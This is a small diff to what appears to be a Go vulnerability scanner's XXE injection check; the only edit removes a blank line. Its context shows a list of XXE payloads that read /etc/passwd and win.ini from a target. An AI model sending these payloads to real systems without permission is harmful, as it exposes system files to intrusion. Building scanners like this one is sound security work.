@@ -40,7 +40,6 @@ func NewXMLExternalEntityInjectionXxe(target string) *XMLExternalEntityInjection
 	}
 }
 
-
 var xxePayloads = []string{
 	`<?xml version="1.0"?><!DOCTYPE root [<!ENTITY test SYSTEM 'file:///etc/passwd'>]><root>&test;</root>`,
 	`<?xml version="1.0"?><!DOCTYPE root [<!ENTITY test SYSTEM 'file:///c:/windows/win.ini'>]><root>&test;</root>`,
